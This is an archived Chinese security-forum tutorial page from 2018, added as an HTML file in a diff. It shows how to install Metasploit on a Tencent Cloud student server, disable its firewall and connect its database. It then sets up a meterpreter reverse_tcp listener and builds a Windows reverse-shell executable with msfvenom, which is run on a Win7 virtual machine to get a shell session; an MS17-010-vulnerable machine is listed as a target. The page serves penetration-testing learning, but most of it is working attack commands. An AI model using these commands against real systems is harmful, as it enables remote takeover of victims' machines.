@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>利用腾讯云1元服务器低成本搭建外网Metasploit</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>利用腾讯云1元服务器低成本搭建外网Metasploit</h1>
+
+<div class="meta">
+
+作者：ximcx0101
+
+<br>
+
+发布时间：2018-06-03 17:22:02
+
+<br>
+
+浏览：17253
+
+&nbsp;&nbsp;
+
+评论：30
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">利用腾讯云1元服务器低成本搭建外网Metasploit</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-06-03 17:22:02</span>
+<span class="meta_comments"><a href="articles-46187.html#comments">30</a></span>
+                        <span class="meta_author"><a href="members-profile-12296.html" title="ximcx0101" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ximcx0101</a></span>
+                        <span class="meta_eyes">17253</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font size="5"><font size="5">本文中心不是能不能买学生服务器，，中心是腾讯云服务器不用借助第三方工具做内网穿透。网上大部分是借助ngrok做内网穿透。。。。</font><br>
+<font size="5"><br>
+</font><br>
+准备工作：<br>
+腾讯云服务器（本文使用腾讯云1元学生服务器），Xshell5，一台存在MS17010漏洞的机器，一双勤劳的双手<br>
+腾讯云一元云服务器地址（以前是1元，现在不知道是多少了）：<br>
+</font><font size="5"><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fcloud.tencent.com%2Fact%2Fcampus" target="_blank">https://cloud.tencent.com/act/campus</a></font><font size="5"><br>
+</font><br>
+<font size="5"><font color="#ff0000">【重要】----记得把服务器外网IP转换成弹性IP（转换免费）~~</font><br>
+<br>
+</font><font size="5">正文：</font><br>
+<font size="5">本教程在腾讯云Ubuntu Server 16.04.1 LTS 64位上测试通过~~~<br>
+先把服务器装成，腾讯云Ubuntu Server 16.04.1 LTS 64位</font><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729aafec14215a98ec8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729aafec14215a98ec8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5">登录到Ubuntu系统后，首先切换成root用户</font><br>
+<font size="5"><div id="code0"><pre><code class="php">sudo su</code></pre></div></font><font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729d7f3f67be14707c1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729d7f3f67be14707c1.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">关闭防火墙：<div id="code1"><pre><code class="php">ufw disable</code></pre></div>记得reboot重启下</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">在正式开始安装之前，我们先来更新下腾讯云系统相关组件确保它处于最新的安装包(如果弹出来询问你，全部回车就可以了)：</font><br>
+<font size="5"><div id="code2"><pre><code class="php">sudo apt-get update<br>
+sudo apt-get upgrade</code></pre></div></font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">在更新完成后下面我们来安装一些必要的库文件，这些库文件的安装与否将直接影响到 metasploit 的安装：</font><br>
+<font size="5"><div id="code3"><pre><code class="php">sudo apt-get install build-essential libssl-dev libreadline-dev libpq5 libpq-dev libreadline5 libpcap-dev openjdk-7-jre git-core autoconf postgresql libsqlite3-dev pgadmin3 curl zlib1g-dev libxml2-dev curl zlib1g-dev libxslt1-dev vncviewer libyaml-dev</code></pre></div></font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">接着我们先来安装 Nmap ，当使用 metasploit 进行扫描时需要调用它（根据个人需要选择安装）：</font><br>
+<font size="5"><div id="code4"><pre><code class="php">sudo apt-get install nmap</code></pre></div></font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">我们的准备工作算是做完了，接下来就是正常安装Metasploit了<br>
+安装Metasploit（安装会有点慢，不要慌，请耐心等待）</font><font size="5">记得去掉下[url]标签，t00ls会自己加上~~~<div id="code5"><pre><code class="php">curl [url=https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb]https://raw.githubusercontent.co ... ppers/msfupdate.erb[/url] &gt; msfinstall<br>
+ <br>
+<br>
+chmod 755 msfinstall<br>
+<br>
+./msfinstall</code></pre></div></font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">安装postgresql数据库,依次执行下面的命令（安装数据库时会自动创建系统用户postgres、数据库用户postgres、数据库postgres）：</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5"><div id="code6"><pre><code class="php">apt-get install postgresql&nbsp; &nbsp; //安装postgresql数据库<br>
+su - postgres&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//切换到postgres用户<br>
+psql&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //登陆postgresql数据库，首次登陆没有密码<br>
+\password postgres&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //修改数据库用户postgres的密码</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729291686227c64fb9d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729291686227c64fb9d.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">启动Metasploit(会发现数据库链接失败)</font><br>
+<font size="5"><div id="code7"><pre><code class="php">msfconsole</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729341f2712014fb4c9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729341f2712014fb4c9.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">进入后执行(查看数据库链接状态)：</font><br>
+<font size="5"><div id="code8"><pre><code class="php">db_status</code></pre></div></font><font size="5"><br>
+</font><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729341f2712014fb4c9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729341f2712014fb4c9.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5">发现数据库链接失败，不要慌，问题不大，执行下面的语句(注意密码为刚刚修改的postgress密码)：</font><br>
+<font size="5"><div id="code9"><pre><code class="php">db_connect postgres:这里填你刚刚修改的数据库密码@127.0.0.1/1500/metasploit3</code></pre></div></font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729e794d0dac07c28ed.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729e794d0dac07c28ed.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font size="5"><br>
+</font><br>
+<font size="5">这时候再执行：<div id="code10"><pre><code class="php">db_status</code></pre></div>，会发现链接成功。</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/180603172901fb82c9eda6a2fd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/180603172901fb82c9eda6a2fd.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><br>
+<font size="5">搜索下smb可以看到有很多模块，当然也有MS17010</font><font size="5"><br>
+</font><br>
+<font size="5"><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/180603172997f522a2a5981e18.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/180603172997f522a2a5981e18.png" class="size-full visible animated" width="480px"></a></div><br>
+</font><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729802d29a9480c95af.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729802d29a9480c95af.png" class="size-full visible animated" width="480px"></a></div><br>
+<font size="5"><br>
+<br>
+接下来我们生成木马测试，注意，这里生成木马是重点，生成木马之前请先去MSF监听起来，然后新开一个SSH窗口去执行生成木马的命令，不然可能会生成木马失败。<br>
+<br>
+<br>
+先执行MSF监听的命令：<div id="code11"><pre><code class="php">use exploit/multi/handler<br>
+set payload windows/x64/meterpreter/reverse_tcp<br>
+show options<br>
+set LHOST 这里是你腾讯云的内网IP(可用ifconfig查看)<br>
+set LPORT 你想监听的端口<br>
+run</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/18060317296a2d959313fc82af.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/18060317296a2d959313fc82af.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+然后执行生成木马的命令（注意这里生成木马的时候LHOST是你的外网IP，端口是你监听的端口）：<div id="code12"><pre><code class="php">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=腾讯云外网IP LPORT=1234 -f exe &gt;x64.exe</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729a22b7361e0f78af5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729a22b7361e0f78af5.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+接下来我们去win7虚拟机执行生成的Payload文件：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729a4aaccd7af91bb61.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729a4aaccd7af91bb61.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+得到反弹的shell会话<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/1806031729dc92f9f8134da426.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/1806031729dc92f9f8134da426.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1806/180603172980058cf759060252.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1806/180603172980058cf759060252.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+小结下踩过的坑：<br>
+<br>
+1.我用本机kali里面的MSF生成的payload（msf版本和服务器安装的不一样，但是填的是服务器的反弹IP），去靶机上执行，发现服务器这边没得到会话，原因是因为msf版本不一样，所以反弹不过去，我用服务器的msf生成payload，到靶机上去执行，成功反弹。<br>
+<br>
+2.在服务器上生成payload失败，原因是因为msf没在服务器上先监听起来，我也不知道为什么要监听了才能生成payload，估计是抽风吧。正因为这第二个坑，才有了第一个坑。最后我发现服务器开启监听后居然能生成payload了。。。<br>
+<br>
+</font><br>
+<br>
+<font size="5"><br>
+</font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/22/96_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12296.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">ximcx0101</span></a><span class="posts">40篇文章</span><span class="posts">319篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
